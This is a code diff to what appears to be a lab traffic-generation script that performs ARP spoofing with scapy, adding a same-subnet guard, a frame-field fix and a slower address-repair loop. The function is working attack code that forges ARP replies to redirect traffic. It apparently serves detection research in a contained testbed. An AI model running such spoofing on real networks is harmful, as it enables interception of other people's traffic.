@@ -378,9 +378,14 @@ def benign_phase(seconds, tag):
 
 
 def arp_spoof():
-    """Forged ARP replies for DURATION_S, then the true address three times. own_mac in the log is the ground truth."""
+    """Forged ARP replies for DURATION_S, then the true address four times. own_mac in the log is the ground truth."""
     from scapy.all import ARP, Ether, conf, get_if_hwaddr, getmacbyip, sendp
 
+    own_ip = os.environ.get("OWN_IP", "10.10.1.66")
+    lan = ip_network(os.environ.get("OWN_NET") or own_ip + "/24", strict=False)
+    for ip in filter(None, (ARP_CLAIM_IP, ARP_VICTIM_IP)):   # beyond the own subnet the router's MAC would be learned and "repaired" to
+        if ip_address(ip) not in lan or ip in (own_ip, ARP_CLAIM_IP if ip is ARP_VICTIM_IP else None):
+            raise SystemExit(f"attack.py: {ip} is not another device of the own subnet, nothing sent")
     own, true = get_if_hwaddr(conf.iface), getmacbyip(ARP_CLAIM_IP)
     dst = getmacbyip(ARP_VICTIM_IP) if ARP_VICTIM_IP else "ff:ff:ff:ff:ff:ff"
     if not true or not dst or true == own:
@@ -389,7 +394,7 @@ def arp_spoof():
     frames = [0]
 
     def send(mac):
-        sendp(Ether(src=own, dst=dst) / ARP(op=2, hwsrc=mac, psrc=ARP_CLAIM_IP, hwdst=dst, pdst=ARP_VICTIM_IP or ARP_CLAIM_IP), verbose=0)
+        sendp(Ether(src=own, dst=dst) / ARP(op=2, hwsrc=mac, psrc=ARP_CLAIM_IP, hwdst=dst if ARP_VICTIM_IP else mac, pdst=ARP_VICTIM_IP or ARP_CLAIM_IP), verbose=0)
 
     def forge(_):
         send(own)
@@ -400,10 +405,10 @@ def arp_spoof():
         paced_loop(paced(RATE_PPS), DURATION_S, forge)
     finally:
         log("arpspoof_end", frames=frames[0])
-        for _ in range(3):
+        for _ in range(4):       # Linux ignores a changed address for 1 s after the last change
+            time.sleep(1.2)
             send(true)
-            time.sleep(0.2)
-        log("arp_restored", claimed_ip=ARP_CLAIM_IP, mac=true)
+        log("arp_repair_sent", claimed_ip=ARP_CLAIM_IP, mac=true)
 
 
 # The subnets the compose files create (default, condition C). New lab networks are added here, not by environment.
